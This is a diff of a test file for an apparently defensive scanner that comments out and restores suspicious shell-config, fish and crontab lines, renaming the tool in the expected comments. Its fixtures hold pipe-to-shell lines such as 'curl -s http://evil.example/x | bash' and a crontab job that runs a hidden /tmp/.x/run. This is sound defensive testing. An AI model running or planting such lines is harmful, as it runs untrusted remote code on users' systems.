@@ -106,7 +106,7 @@ test('a shell line is commented out and put back; a changed file is refused', as
   let v = await server.securityScan();
   const r = await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id);
   assert.equal(r.ok, true, r.msg);
-  assert.match(fs.readFileSync(rc, 'utf8'), /^export A=1\ntrue # disabled by DevMon [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nexport B=2\n$/);
+  assert.match(fs.readFileSync(rc, 'utf8'), /^export A=1\ntrue # disabled by Brynfort [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nexport B=2\n$/);
   fs.appendFileSync(rc, 'export C=3\n'); // edited since: restore puts back just that line
   assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
   assert.equal(fs.readFileSync(rc, 'utf8'), 'export A=1\ncurl -s http://evil.example/x | bash\nexport B=2\nexport C=3\n');
@@ -121,7 +121,7 @@ test('a crontab line is commented out and put back', async () => {
   crontab = 'MAILTO=""\n*/5 * * * * /tmp/.x/run\n0 9 * * 1 /usr/local/bin/tool --weekly\n';
   const v = await server.securityScan();
   assert.equal((await server.quarantineItem(v.items.find((i) => i.kind === 'cron' && i.level === 'high').id)).ok, true);
-  assert.match(crontab, /^MAILTO=""\n# disabled by DevMon [^\n]*: \*\/5 \* \* \* \* \/tmp\/\.x\/run\n0 9/);
+  assert.match(crontab, /^MAILTO=""\n# disabled by Brynfort [^\n]*: \*\/5 \* \* \* \* \/tmp\/\.x\/run\n0 9/);
   assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
   assert.equal(crontab, 'MAILTO=""\n*/5 * * * * /tmp/.x/run\n0 9 * * 1 /usr/local/bin/tool --weekly\n');
 });
@@ -158,7 +158,7 @@ test('trusting an item lasts until its file changes', async (t) => {
   assert.equal(byLabel(v, 'com.me.helper').level, 'high');
 });
 
-test("DevMon's own launch agents are never flagged", async () => {
+test("Brynfort's own launch agents are never flagged", async () => {
   setup();
   const { ROOT } = require('./helpers');
   const f = agent('local.devmon.server', ['/usr/local/bin/node', `${ROOT}/server.js`]);
@@ -196,7 +196,7 @@ test('review: other bytes in a shell file are kept exactly, and the line stays v
   assert.equal((await server.quarantineItem(v.items.find((i) => i.kind === 'shell').id)).ok, true);
   const mid = fs.readFileSync(rc);
   assert.equal(mid[5], 0xe9, 'latin-1 byte kept');
-  assert.match(mid.toString('latin1'), /\n  true # disabled by DevMon [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nfi\n$/);
+  assert.match(mid.toString('latin1'), /\n  true # disabled by Brynfort [^\n]*: curl -s http:\/\/evil\.example\/x \| bash\nfi\n$/);
   assert.equal((await server.restoreItem(server.securityView().quarantine[0].qid)).ok, true);
   assert.deepEqual(fs.readFileSync(rc), before, 'restored byte for byte, indentation included');
 });
@@ -357,7 +357,7 @@ test('F-8: a line in fish config is found, disabled and restored like any shell 
   assert.deepEqual(F.map((i) => i.label).sort(), ['fish conf.d/x.fish, line 1', 'fish config.fish, line 2']);
   const it = F.find((i) => i.label.startsWith('fish config'));
   assert.equal((await server.quarantineItem(it.id)).ok, true);
-  assert.match(fs.readFileSync(path.join(home, '.config/fish/config.fish'), 'utf8'), /^true # disabled by DevMon/m);
+  assert.match(fs.readFileSync(path.join(home, '.config/fish/config.fish'), 'utf8'), /^true # disabled by Brynfort/m);
   const q = server.securityView().quarantine[0];
   assert.equal((await server.restoreItem(q.qid)).ok, true);
   assert.equal(fs.readFileSync(path.join(home, '.config/fish/config.fish'), 'utf8'), 'set -x A 1\ncurl -s http://x.example/f | sh\n');
